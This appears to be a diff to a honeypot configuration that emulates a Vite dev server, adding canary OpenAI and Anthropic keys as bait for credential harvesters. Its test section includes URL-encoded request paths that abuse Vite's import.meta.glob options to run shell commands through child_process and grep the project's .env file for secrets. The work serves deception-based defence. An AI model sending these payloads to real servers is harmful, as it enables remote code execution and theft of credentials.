@@ -21,6 +21,11 @@
 # answered; recordings/lab/ the lab host's own files), which internal/vite's replay test replays;
 # the core answers the app's own files (site below) from them and the rest from the emulation.
 #
+# Bait for the key harvesters that come through this bug: an OpenAI key in the project's .env and
+# an Anthropic key exported in ~/.bash_aliases (and so in the dev server's environment). Both are
+# canaries: each session reads its own key, in the provider's format; the keys exist nowhere and
+# nothing here calls a provider.
+#
 # Enabled in the shipped persona. Replies outside the recordings are emulated from Vite's source and
 # checked against three more lab runs (recordings 400-704: Range, ?raw/?url/?inline, JSON imports,
 # import.meta.env, restarts and exits, HMR errors); what still differs is listed, with the reason,
@@ -64,7 +69,11 @@ hosts:
       /home/azureuser/.ssh: "0700 azureuser azureuser"
       /home/azureuser/.ssh/config: "0600 azureuser azureuser"
       /home/azureuser/.bash_history: "0600 azureuser azureuser"
+      /home/azureuser/.bash_aliases: "0644 azureuser azureuser"
       /home/azureuser/merchant-dashboard/.env: "0664 azureuser azureuser"
+    # from ~/.bash_aliases, in the tmux shell that started the dev server
+    env:
+      ANTHROPIC_API_KEY: "${issued:anthropic:azureuser}"
     # in tmux since the last reboot: npm, the script's shell, Vite's node process and its esbuild service
     procs:
       - {pid: 1187, ppid: 1, user: azureuser, cmd: "tmux new -s dash"}
@@ -86,6 +95,11 @@ hosts:
         AZURE_TENANT_ID=5c1e3a4b-8d2f-4e6a-9b17-2f0c6d8e4a31
         AZURE_CLIENT_ID=d3f8a1c6-72e4-4b9a-a05d-6c1e9f3b7a28
         AZURE_CLIENT_SECRET=${issued:entra-app:d3f8a1c6-72e4-4b9a-a05d-6c1e9f3b7a28}
+        # scripts/summarize-disputes.mjs (the dispute notes summary on the dashboard)
+        OPENAI_API_KEY=${issued:openai:merchant-dashboard}
+      /home/azureuser/.bash_aliases: |
+        alias dash='tmux a -t dash'
+        export ANTHROPIC_API_KEY=${issued:anthropic:azureuser}
       /home/azureuser/.ssh/config: |
         Host db01
             HostName bwp-db01.corp.brindlewoodpay.example
@@ -115,6 +129,10 @@ trees:
 # port, -plugin-listen vite=ADDR on an address of the tarpit's own
 services:
   - {name: vite, engine: vite, host: bwp-fe-dev01, ports: [5173]}
+# the LLM keys: each session reads its own, cred_issued says which canary; the keys exist nowhere
+canaries:
+  - {name: llm-openai, realm: openai, user: merchant-dashboard}
+  - {name: llm-anthropic, realm: anthropic, user: azureuser}
 crumbs:
   bwp-db01:
     /etc/postgresql/16/main/pg_hba.conf: |
@@ -182,6 +200,8 @@ tests:
         # two lines of output: the query has a line break, which import analysis cannot resolve (as recorded)
         expect: {status: 500, contains: ['uid=1000(azureuser) gid=1000(azureuser)', '\n/home/azureuser/merchant-dashboard\"'], stage: 2}
       - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7Bquery:Function%60return%20process.getBuiltinModule(%22child_process%22).execSync(%22grep%20-c%20postgresql%20.env%22).toString().trim()%60%60%60%7D)%7D/z'}
+        expect: {status: 200, contains: ['/src/App.jsx?1'], not_contains: ['${issued']}
+      - request: {listener: vite, path: '/@id/__vite-browser-external:y$%7Bimport.meta.glob(%22/src/*.jsx%22,%7Bquery:Function%60return%20process.getBuiltinModule(%22child_process%22).execSync(%22grep%20-c%20OPENAI_API_KEY%20.env%22).toString().trim()%60%60%60%7D)%7D/z'}
         expect: {status: 200, contains: ['/src/App.jsx?1'], not_contains: ['${issued']}
   - name: a computed key in glob options runs, as the key Vite does not know
     steps:
